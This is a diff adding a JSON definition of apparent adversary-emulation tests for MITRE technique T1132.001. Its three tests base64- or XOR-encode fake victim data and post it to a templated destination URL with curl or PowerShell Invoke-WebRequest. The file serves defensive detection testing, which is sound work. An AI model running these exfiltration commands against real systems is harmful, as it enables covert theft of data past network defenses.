@@ -1,0 +1,25 @@
+{
+  "ID": "T1132.001",
+  "Title": "Data Encoding: Standard Encoding",
+  "Description": "Adversaries encode command and control or exfiltrated data using standard encoding schemes (such as base64 or XOR) to obscure its content from network defenses before transmitting it over a communications channel.",
+  "atomic_tests": [
+    {
+      "title": "Base64 Encoded data.",
+      "auto_generated_guid": "1164f70f-9a88-4dff-b9ff-dc70e7bf0c25",
+      "description": "Base64 encodes a fake SSN string and posts it via curl to a destination URL.",
+      "command": "echo -n 111-11-1111 | base64\ncurl -XPOST #{base64_data}.#{destination_url}\n"
+    },
+    {
+      "title": "Base64 Encoded data (freebsd)",
+      "auto_generated_guid": "2d97c626-7652-449e-a986-b02d9051c298",
+      "description": "Base64 encodes a fake SSN string using b64encode and posts it via curl to a destination URL.",
+      "command": "echo -n 111-11-1111 | b64encode -r -\ncurl -XPOST #{base64_data}.#{destination_url}\n"
+    },
+    {
+      "title": "XOR Encoded data.",
+      "auto_generated_guid": "c3ed6d2a-e3ad-400d-ad78-bbfdbfeacc08",
+      "description": "XOR encodes plaintext victim-like data with a key and posts the encoded result via an HTTP POST request.",
+      "command": "$plaintext = ([system.Text.Encoding]::UTF8.getBytes(\"#{plaintext}\"))\n$key = \"#{key}\"\n$cyphertext =  @();\nfor ($i = 0; $i -lt $plaintext.Count; $i++) {\n $cyphertext += $plaintext[$i] -bxor $key[$i % $key.Length];\n}\n$cyphertext = [system.Text.Encoding]::UTF8.getString($cyphertext)\n[System.Net.ServicePointManager]::Expect100Continue = $false\nInvoke-WebRequest -Uri #{destination_url} -Method POST -Body $cyphertext -DisableKeepAlive\n"
+    }
+  ]
+}
